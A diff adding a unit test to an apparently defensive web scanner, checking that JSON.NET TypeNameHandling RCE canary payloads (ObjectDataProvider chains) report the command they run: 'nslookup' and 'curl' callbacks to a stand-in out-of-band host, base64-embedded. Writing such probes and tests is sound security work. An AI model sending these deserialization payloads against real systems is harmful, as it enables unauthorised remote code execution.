@@ -839,6 +839,20 @@ class TestDotnetOobNslookupVariant(unittest.TestCase):
         self.assertTrue(any('"/c curl http://tok123.oob.test/"' in r for r in raws), raws)
         self.assertTrue(any('"/c nslookup tok123.oob.test"' in r for r in raws), raws)
 
+    def test_command_field_matches_what_the_canary_runs(self):
+        # 2026-12-02: the nslookup canary reported command="http://tok…/" (the URL), so the
+        # report/extension showed "fetch http://…" for a payload that runs `nslookup tok…`.
+        with patch("Analyze.payloadMutation.get_oob_domain", return_value="tok123.oob.test"), \
+             patch("Analyze.payloadMutation.os.path.exists", return_value=False):
+            out = PayloadMutation({"suggested_probe": "jsonnet", "exploit_type": "JSON.NET TypeNameHandling RCE"},
+                                  {"value": "x", "location": "raw_body", "name": "payload"})._mutate_dotnet_oob()
+        canaries = [r for r in out if r.get("type") == "dotnet_jsonnet_oob"]
+        by_chain = {r["chain"]: r for r in canaries}
+        self.assertEqual(by_chain["ObjectDataProvider: dns callback"]["command"], "nslookup tok123.oob.test")
+        self.assertEqual(by_chain["ObjectDataProvider: http callback"]["command"], "curl http://tok123.oob.test/")
+        for r in canaries:
+            self.assertIn(f'"/c {r["command"]}"', base64.b64decode(r["payload"]).decode())
+
     def test_path_form_domain_skips_nslookup(self):
         # Token lives in the URL path (host:port/<token>) — a DNS lookup could never carry it.
         for domain in ("127.0.0.1:9000/tok", "oob.test.local/tok", "127.0.0.1"):
